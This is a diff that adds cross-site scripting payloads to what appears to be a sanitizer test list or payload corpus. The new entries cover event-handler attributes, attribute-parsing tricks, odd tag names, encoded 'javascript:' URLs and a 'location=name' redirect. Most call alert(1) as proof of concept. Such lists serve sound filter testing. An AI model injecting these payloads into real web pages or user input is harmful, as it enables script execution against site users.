@@ -28,3 +28,25 @@ String.fromCharCode(88,83,83)
 # JSON Unicode-escaped XSS payloads
 {"bio":"\u003csvg/onload=alert(1)\u003e"}
 {"note":"\u003cimg src=x onerror=alert(1)\u003e"}
+
+# Attributes as a browser reads them: quoted '>', stray '=', unusual tag names
+<img alt=">" src=x onerror=alert(1)>
+<img src=x = onerror=alert(1)>
+<x_ onfocus=alert(1) autofocus tabindex=1>
+<x:y onclick=alert(1)>
+<x<script>alert(1)</script>
+<a x="><script>alert(1)</script>
+<img x="><img src=x onerror=alert(1)>
+
+# Event handlers outside the fixed list
+<video onloadstart=alert(1) src=x>
+<audio autoplay ontimeupdate=alert(1) src=/a.mp3>
+
+# Character references ('&' is sent as %26) and white space after the scheme
+<a href="%26#106;avascript:alert(1)">x</a>
+<a href="java%26Tab;script%26colon;alert(1)">x</a>
+javascript: alert(1)
+javascript: a;alert(1)
+javascript: //<LF>alert(1)
+javascript: location=name
+<a href=' javascript: alert (1)'>
